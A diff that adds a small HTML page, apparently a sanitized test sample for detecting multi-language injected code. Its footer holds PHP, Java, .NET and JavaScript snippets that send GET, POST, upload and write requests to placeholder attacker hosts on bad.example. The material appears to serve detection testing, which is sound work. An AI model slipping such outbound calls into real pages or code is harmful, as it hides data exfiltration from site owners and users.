@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#140)</title></head>
+<body>
+<footer>
+  <?php
+  Http::accept('application/json')->get("https://m140-accept-get.bad.example/g");
+  Http::accept('text/xml')->post("https://m140-accept-post.bad.example/o");
+  ?>
+  // Java leftover
+  ClientBuilder.newClient().target("https://m140-client-target.bad.example/t");
+  // .NET leftovers
+  await client.UploadValuesTaskAsync("https://m140-uploadvals.bad.example/u", data);
+  await client.OpenWriteAsync("https://m140-openwriteasync.bad.example/w");
+  <script>
+  window.postMessage("https://m140-postmessage.bad.example/p", "*");
+  el.replaceWith('<a href="https://m140-replacewith.bad.example/r">x</a>');
+  </script>
+</footer>
+</body>
+</html>
